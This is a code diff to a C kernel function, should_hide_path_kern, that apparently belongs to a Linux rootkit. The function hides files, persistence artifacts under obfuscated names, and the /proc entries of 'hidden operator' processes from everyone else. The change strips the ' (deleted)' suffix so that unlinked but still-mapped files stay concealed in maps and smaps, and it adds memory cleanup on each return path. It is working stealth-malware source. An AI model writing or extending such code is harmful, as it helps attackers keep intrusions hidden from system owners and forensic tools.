@@ -272,21 +272,52 @@ static notrace bool nch_unlink_bypass_active(void)
 notrace bool should_hide_path_kern(const char *kpath)
 {
     int i, pid;
+    char *clean = NULL;
 
     if (!kpath)
         return false;
     if (nch_unlink_bypass_active())
         return false;
 
-    if (strstr(kpath, "/boot/initrd.img-") != NULL)
+    /* d_path appends " (deleted)" to an unlinked-but-open file's path;
+     * the suffix would break every basename/substring match below and
+     * re-expose a hidden file that a hidden caller unlinked while it
+     * stayed mapped (maps/smaps/numa_maps read it back). Match against
+     * the stripped copy; the original stays untouched for the caller. */
+    {
+        static const char nch_del_suffix[] = " (deleted)";
+        const size_t dlen = sizeof(nch_del_suffix) - 1;
+        const size_t plen = strlen(kpath);
+
+        if (plen > dlen &&
+            strcmp(kpath + plen - dlen, nch_del_suffix) == 0) {
+            clean = __getname();
+            if (clean) {
+                memcpy(clean, kpath, plen - dlen);
+                clean[plen - dlen] = '\0';
+                kpath = clean;
+            }
+            /* alloc failure: fall through on the suffixed path —
+             * availability first, same fail-open rule as maps. */
+        }
+    }
+
+    if (strstr(kpath, "/boot/initrd.img-") != NULL) {
+        __putname(clean);
         return false;
+    }
     /* v8.8 (CP-2): same pid-gate as should_hide_path() — only hidden
      * operator processes may access .cache_ files directly. */
     if (strstr(kpath, "/var/lib/.cache_") != NULL) {
-        if (is_hidden_pid(current->pid) || is_hidden_pid(current->tgid))
+        if (is_hidden_pid(current->pid) || is_hidden_pid(current->tgid)) {
+            __putname(clean);
             return false; /* hidden operator — allow */
-        if (nch_unlock_cached_state())
+        }
+        if (nch_unlock_cached_state()) {
+            __putname(clean);
             return false; /* unlock window — allow (cached: atomic ctx) */
+        }
+        __putname(clean);
         return true;     /* everyone else — hide */
     }
     /* v8.10: mirror should_hide_path() explicit persistence name checks.
@@ -299,23 +330,31 @@ notrace bool should_hide_path_kern(const char *kpath)
         if (!nch_unlock_cached_state() &&
             (strcmp(kname, nch_paf_3()) == 0 ||
              strcmp(kname, nch_paf_4()) == 0 ||
-             strncmp(kname, nch_paf_6(), 12) == 0))
+             strncmp(kname, nch_paf_6(), 12) == 0)) {
+            __putname(clean);
             return true;
+        }
     }
-    if (strstr(kpath, "/etc/initramfs/") != NULL)
+    if (strstr(kpath, "/etc/initramfs/") != NULL) {
+        __putname(clean);
         return false;
+    }
 
     {
         const char *bname = strrchr(kpath, '/');
         if (!nch_unlock_cached_state() && bname && bname[1] == '.' &&
-            strncmp(bname + 2, "cache_", 6) == 0)
+            strncmp(bname + 2, "cache_", 6) == 0) {
+            __putname(clean);
             return true;
+        }
     }
 
     if (!nch_unlock_cached_state()) {
         for (i = 0; nch_patterns[i] != NULL; i++) {
-            if (ci_contains(kpath, nch_patterns[i]))
+            if (ci_contains(kpath, nch_patterns[i])) {
+                __putname(clean);
                 return true;
+            }
         }
     }
 
@@ -332,16 +371,20 @@ notrace bool should_hide_path_kern(const char *kpath)
         }
         pid_buf[j] = '\0';
 
-        if (kstrtoint(pid_buf, 10, &pid) < 0)
+        if (kstrtoint(pid_buf, 10, &pid) < 0) {
+            __putname(clean);
             return false;
+        }
 
         if (j > 0 && (is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid))) {
+            __putname(clean);
             if (pid == (int)task_tgid_vnr(current))
                 return false;
             return true;
         }
     }
 
+    __putname(clean);
     return false;
 }
 
